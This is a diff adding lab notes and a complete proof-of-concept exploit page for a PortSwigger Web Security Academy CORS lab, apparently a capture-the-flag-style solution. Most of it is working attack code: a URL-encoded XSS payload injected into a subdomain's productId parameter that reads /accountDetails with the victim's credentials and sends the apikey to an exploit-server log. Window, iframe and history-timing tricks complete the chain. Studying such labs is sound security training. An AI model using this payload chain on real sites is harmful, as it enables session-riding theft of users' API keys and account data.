@@ -1,0 +1,46 @@
+## Lab: CORS vulnerability with trusted insecure protocols (PortSwigger Web Security Academy)
+
+Proof-of-concept page for the **CORS vulnerability with trusted insecure protocols** (Expert) lab, combining a reflected XSS payload on a subdomain (`stock.<lab-id>`) with navigation/history timing (`?race`) to retrieve `/accountDetails` data (`apikey`) and send it to an exploit server log endpoint.
+
+### Key Mechanics Tested
+- **Trusted insecure protocol / origin:** abusing trust toward an insecure (`http://`) origin/subdomain context in a cross-origin `fetch(..., { credentials: 'include' })` flow.
+- **XSS to data exfiltration:** injecting an `<img src=x onerror="...">` payload into `productId` to read `/accountDetails` JSON and forward `d.apikey` to `/log`.
+- **Window & history timing (`?race`):** coordinating `window.open(...)`, `<iframe>` navigation (`/exploit?a` → `/exploit?b`), timeouts, and `history.back()`.
+
+### Notes
+- Replace session-specific lab and exploit-server IDs with placeholders before committing to a public repository.
+- Behavior depends on browser policies (`SameSite`, CORS/CSP, popup handling) and timing.
+- **Disclaimer:** Educational lab notes only.
+
+
+<!DOCTYPE html>
+<html>
+<head>
+    <title>XSS Exploit - Race Condition</title>
+</head>
+<body>
+    <script>
+        var xss = "http://stock.LAB-ID.web-security-academy.net/?productId=%3Cimg%20src%3Dx%20onerror%3D%22fetch%28%27https%3A%2F%2FLAB-ID.web-security-academy.net%2FaccountDetails%27%2C%7Bcredentials%3A%27include%27%7D%29.then%28r%3D%3Er.json%28%29%29.then%28d%3D%3E%7Bfetch%28%27https%3A%2F%2Fexploit-LAB-ID.exploit-server.net%2Flog%3Fapikey%27%2BencodeURIComponent%28d.apikey%29%29%3B%7D%29%3B%22%3E&storeId=foo";
+
+        if (window == top && location.search == '?race') {
+            var f = document.createElement('iframe');
+            f.src = '/exploit?a';
+            document.documentElement.appendChild(f);
+            onload = function() {
+                setTimeout(function() {
+                    f.onload = function() {
+                        f.onload = null;
+                        location = xss;
+                        f.contentWindow.history.back();
+                    };
+                    f.contentWindow.location = '/exploit?b';
+                }, 50);
+            };
+        } else if (window == top) {
+            var w = window.open(xss);
+            setTimeout(function() { w.location = '?race'; }, 3000);
+        }
+    </script>
+    <h1>Exploiting XSS with Race Condition...</h1>
+</body>
+</html>
